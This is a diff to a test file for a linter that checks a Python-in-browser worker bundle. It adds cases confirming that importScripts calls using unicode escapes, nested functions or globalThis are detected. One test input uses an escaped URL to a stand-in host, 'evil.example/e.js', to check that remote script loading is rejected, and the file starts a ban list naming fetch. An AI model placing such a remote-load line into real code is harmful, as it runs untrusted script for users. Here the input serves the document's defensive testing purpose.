@@ -93,6 +93,27 @@ describe("pyWorker profile: importScripts mutants (exactly one identity-bound ca
   });
 });
 
+describe("pyWorker profile: escapes and nesting", () => {
+  const A = "/pyright/codebaxEngine.js";
+  const T = "/pyright/typeshed-stdlib.js";
+  it("treats an identifier written with a unicode escape as the same name: one such call passes, a second call fails", () => {
+    const escaped = `\\u0069mportScripts("${A}","${T}");`;
+    expect(lintPyWorkerBundle(worker(escaped, GLUE))).toEqual([]);
+    fails(worker(escaped, IMPORT, GLUE));
+  });
+  it("accepts a literal whose escape evaluates to the same URL and fails one that evaluates to another", () => {
+    expect(lintPyWorkerBundle(worker(`importScripts("\\u002fpyright/codebaxEngine.js","${T}");`, GLUE))).toEqual([]);
+    fails(worker(`importScripts("\\u002fpyright/codebaxEngine.jz","${T}");`, GLUE));
+    fails(worker(`importScripts("\\u002f\\u002fevil.example/e.js","${T}");`, GLUE));
+  });
+  it("fails a second call inside a nested function, and globalThis.importScripts", () => {
+    fails(worker(IMPORT, `function g(){importScripts("${A}","${T}")}`, GLUE));
+    fails(worker(IMPORT, `var h=()=>{importScripts("${A}","${T}")};`, GLUE));
+    fails(worker(`globalThis.importScripts("${A}","${T}");`, GLUE));
+    fails(worker(IMPORT, `globalThis.importScripts("${A}","${T}");`, GLUE));
+  });
+});
+
 describe("pyWorker profile: the ban list and classic-script rules", () => {
   const banned: [string, string][] = [
     ["fetch", 'fetch("/x");'],
